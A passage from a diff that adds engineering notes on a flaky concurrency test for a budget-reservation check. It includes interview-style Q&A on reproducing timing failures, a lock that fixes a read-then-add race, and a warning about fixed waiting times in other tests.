+  Without the delay it passed in three runs, and then 3 of 3 tests about simultaneous chats.
+
+**Interview Q&A:**
+1. *A test fails only sometimes. What do you do?* I do not just run it again. I look for the
+   assumption about time, force the bad order on purpose, and fix the test only when I can make it
+   fail whenever I want.
+2. *How did you know that the test was wrong and not the budget check?* The check for the limit came
+   first and passed. The numbers also fit: limit 7, a reservation is 3, the real cost is 1. After
+   two answers, 1 + 1 + 3 = 5 is allowed, so a late document may start.
+3. *Why does the lock matter?* Reading the sum and adding a reservation are two steps. Without the
+   lock, all read the same old sum, and all believe that they fit.
+
+**Gotchas:**
+- **One flaky test is often not alone.** After the first fix, I searched for other fixed waiting times
+  in tests about the budget and found the chat test, which waited 0.3 seconds. It had passed
+  in the last full run, but failed when I made one question 3 seconds late.
